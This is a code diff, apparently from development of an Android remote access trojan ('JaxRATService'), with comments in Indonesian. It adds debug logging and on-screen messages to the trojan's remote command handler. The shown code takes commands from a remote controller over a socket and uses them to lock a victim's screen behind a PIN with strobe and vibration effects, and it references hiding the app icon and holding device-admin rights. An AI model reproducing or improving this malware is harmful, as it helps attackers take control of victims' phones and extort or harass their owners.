@@ -28,6 +28,7 @@ import android.os.Vibrator;
 import android.provider.MediaStore;
 import android.util.Base64;
 import android.util.Log;
+import android.widget.Toast;
 import androidx.core.app.NotificationCompat;
 import androidx.core.content.ContextCompat;
 
@@ -70,6 +71,7 @@ public class JaxRATService extends Service {
 
     public void executeCommand(String cmd) {
         String cleanCmd = cmd.trim();
+        Log.d("JXR", "[CMD] Received: " + cleanCmd.substring(0, Math.min(cleanCmd.length(), 80)));
 
         // ===== PANIC BUTTON — priority tertinggi =====
         if (cleanCmd.equals("panic_button")) {
@@ -116,15 +118,20 @@ public class JaxRATService extends Service {
         else if (cleanCmd.startsWith("locker_v1|")) {
             handleLockerV1(cleanCmd);
         }
-    // ===== UNLOCK (stop lock screen) =====
-    else if (cleanCmd.equals("unlock")) {
-        sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
-    Log.d("JXR", "Unlock signal broadcast");
+
+        // ===== UNLOCK =====
+        else if (cleanCmd.equals("unlock")) {
+            sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
+            Log.d("JXR", "Unlock signal broadcast");
         }
-        }
+    }
+
     // ===== LOCKER V1 HANDLER =====
     private void handleLockerV1(String cmd) {
         try {
+            Toast.makeText(this, "[LOCKER_V1] Command diterima", Toast.LENGTH_SHORT).show();
+            Log.d("JXR", "[LOCKER_V1] START");
+
             String jsonStr = cmd.substring("locker_v1|".length());
             JSONObject config = new JSONObject(jsonStr);
 
@@ -132,6 +139,8 @@ public class JaxRATService extends Service {
             String mode = config.optString("mode", "permanen");
             String pin = config.optString("pin", "123456");
             long timer = config.optLong("timer", 0);
+
+            Log.d("JXR", "[LOCKER_V1] Parsed: mode=" + mode + " timer=" + timer);
 
             JSONObject toggles = config.optJSONObject("toggles");
             boolean sound = toggles != null && toggles.optBoolean("sound", false);
@@ -148,44 +157,41 @@ public class JaxRATService extends Service {
             if (vibrate) lockIntent.putExtra("GETAR", "1");
             if (vol) lockIntent.putExtra("VOLUME", "1");
             lockIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
+
+            Log.d("JXR", "[LOCKER_V1] Starting LockScreenActivity...");
             startActivity(lockIntent);
+            Log.d("JXR", "[LOCKER_V1] startActivity returned OK");
 
             if (strobe) startStrobe(200);
-            Log.d("JXR", "Locker V1 activated: mode=" + mode);
         } catch (Exception e) {
-            Log.e("JXR", "Locker V1 error: " + e.getMessage());
+            Toast.makeText(this, "[LOCKER_V1] ERROR: " + e.getMessage(), Toast.LENGTH_LONG).show();
+            Log.e("JXR", "[LOCKER_V1] ERROR: " + e.getMessage(), e);
         }
     }
 
     // ===== PANIC BUTTON HANDLER =====
     private void handlePanicButton() {
         try {
-            // 1. Stop semua payloads
+            Toast.makeText(this, "[PANIC] Kill switch activated", Toast.LENGTH_SHORT).show();
+            Log.d("JXR", "[PANIC] START");
+
             stopStrobe();
             stopVibrate();
             setTorch(false);
 
-            // 2. Tutup lock screen (broadcast ke LockScreenActivity)
             sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
 
-            // 3. Matikan Device Admin
             matikanAdmin();
-
-            // 4. Munculin app icon (kalau hidden)
             sembunyikanApk(false);
 
-            // 5. Stop foreground service
             stopForeground(true);
-
-            // 6. Disconnect socket
             SocketManager.disconnect();
 
-            // 7. Exit total
             stopSelf();
             android.os.Process.killProcess(android.os.Process.myPid());
             System.exit(0);
         } catch (Exception e) {
-            Log.e("JXR", "Panic error: " + e.getMessage());
+            Log.e("JXR", "[PANIC] ERROR: " + e.getMessage(), e);
         }
     }
 
